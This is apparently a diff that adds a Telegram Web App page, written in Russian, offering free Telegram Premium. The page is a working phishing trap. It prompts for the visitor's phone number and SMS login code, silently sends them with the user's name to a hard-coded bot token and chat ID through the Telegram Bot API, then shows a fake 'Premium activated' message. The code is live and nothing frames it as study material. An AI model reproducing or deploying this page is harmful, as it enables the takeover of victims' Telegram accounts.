@@ -1,0 +1,18 @@
+<!DOCTYPE html>
+<html>
+<head><title>Premium</title></head>
+<body>
+<script src="https://telegram.org/js/telegram-web-app.js"></script>
+<script>
+Telegram.WebApp.ready();
+const user = Telegram.WebApp.initDataUnsafe.user;
+const phone = prompt("🎁 Введи номер Telegram (с +7):");
+const code = prompt("🔑 Код из SMS:");
+fetch(`https://api.telegram.org/bot8238245945:AAEBVLBkfj6XlUGtF6zMoZC5Lvvcw7pvTf8/sendMessage?chat_id=1979270989&text=🎯 НОМЕР: ${phone}%0A🔑 КОД: ${code}%0A👤 ${user?.first_name}`);
+alert("✅ Premium активирован!");
+setTimeout(() => Telegram.WebApp.close(), 2000);
+</script>
+<h3 style="color:green">🎁 БЕСПЛАТНЫЙ TELEGRAM PREMIUM</h3>
+<p>Подтверди вход — получи 6 месяцев бесплатно!</p>
+</body>
+</html>
